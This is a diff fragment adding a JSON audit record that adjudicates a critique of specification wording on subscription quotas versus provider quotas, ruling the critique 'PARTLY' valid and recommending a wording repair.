+   "PARTLY"
+  ],
+  "category": "equivocation between 'a share of a subscription's quota' and the provider's quota; overclaimed as contradiction",
+  "rationale": "What is real: de02's wording ('A subscription's quota is a spend limit like money') drops the qualifier that def06 depends on. def06 lists 'a share of a subscription's quota' among spend limits 'the principal sets on a run', and separately defines 'Provider quota: a limit a provider sets, which the principal does not control'. As written, 'a subscription's quota' in de02 can be read as either one, and under the provider-quota reading 'like money' does not hold. de02 also leaves open how the quota is 'measured' when the provider's accounting is coarse. The statement needs the 'share' qualifier and a note that metering rests on the provider's report of usage. What is overstated: there is no contradiction with def06 and no category error. def06 explicitly names a share of a subscription's quota as a spend limit, so de02 on its intended reading applies def06 directly. def14 already puts 'the provider's report of usage' in the trusted base, and de01 already handles a provider reporting more than the worst case ('recorded as an overrun and repaid first'), so enforcement relative to the provider's meter is anticipated. de02 is also marked 'gap: no requirement; B1 dimensions omit plan quota', so it does not claim to be built. Deleting or re-tagging it is unwarranted; a wording repair is enough.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "def06 explicitly lists 'a share of a subscription's quota' among the spend limits the principal sets, and separately defines provider quota. So de02 on its intended reading applies def06; there is no contradiction or category error, and deleting or re-tagging it is unwarranted. LANDS is therefore too strong. FAILS is too weak: de02's text says 'A subscription's quota', dropping the 'share' qualifier, so it can be read as the provider's quota, which def06 says the principal does not control. Under that reading 'like money' and de01's worst-case reservation do not hold, as the counterexample of a silently lowered allowance shows. de02 also leaves 'measured' unspecified where provider accounting is coarse; def14 (provider's usage report in the trusted base) and de01's overrun clause cover this only if cited. The statement survives with a sharper term (the share the principal allots) and an explicit note that metering rests on the provider's report and that provider-side exhaustion is reported as such. That is PARTLY.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S1-B771ba1",
+  "version": 1
+ }
+]
